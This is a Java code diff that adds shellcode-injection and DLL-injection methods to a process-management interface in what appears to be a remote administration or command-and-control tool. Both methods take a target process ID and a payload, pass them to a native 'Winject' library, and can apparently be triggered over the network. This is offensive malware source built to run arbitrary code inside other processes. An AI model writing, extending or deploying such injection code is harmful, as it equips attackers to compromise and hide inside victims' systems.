@@ -4,6 +4,7 @@ import java.time.format.DateTimeFormatter;
 import sysman.GlobalTypes.InboundData;
 import sysman.GlobalTypes.OutboundData;
 import sysman.GlobalTypes.Processc;
+import sysman.lib.Jysec.Winject;
 
 import java.io.*;
 import java.nio.ByteBuffer;
@@ -143,6 +144,66 @@ public interface ProcessAPI extends APIConfig {
        return data;
     }
 
+    default OutboundData injectShellcode(InboundData in, Boolean isNet) {
+        if(!isNet)
+            locInjectProcess(in);
+        if(!valProcessInjection(in))
+            return validationFail();
+        OutboundData data = new OutboundData();
+        long pid=(Integer) in.getArguments().getFirst();
 
-    // jni involved process stuff
+        String  shellcode=in.getArguments().get(1).toString();
+        boolean res= Winject.injectCode(pid,shellcode);
+        if(!isNet  && res) {
+            System.out.println("[*] Process has been injected with PID: " + pid);
+            try {
+                data.init(true);
+            } catch (IOException e) {
+                throw new RuntimeException(e);
+            }
+        }
+        else if(!res) {
+            data.fail();
+            return data;
+        }
+
+        try {
+            data.init(true);
+        } catch (IOException e) {
+            throw new RuntimeException(e);
+        }
+        return data;
+
+    }
+
+    default OutboundData injectDll(InboundData in, Boolean isNet) {
+        if(!isNet)
+            locInjectProcess(in);
+        if(!valProcessInjection(in))
+            return validationFail();
+        OutboundData data = new OutboundData();
+        long pid=(Integer) in.getArguments().getFirst();
+        String  dll=in.getArguments().get(1).toString();
+        boolean res= Winject.injectDll(pid,dll);
+        if(!isNet  && res) {
+            System.out.println("[*] Dll has been injected to Procoess ---> PID: " + pid);
+            try {
+                data.init(true);
+            } catch (IOException e) {
+                throw new RuntimeException(e);
+            }
+        }
+        else if(!res) {
+            data.fail();
+            return data;
+        }
+
+        try {
+            data.init(true);
+        } catch (IOException e) {
+            throw new RuntimeException(e);
+        }
+        return data;
+    }
+
 }
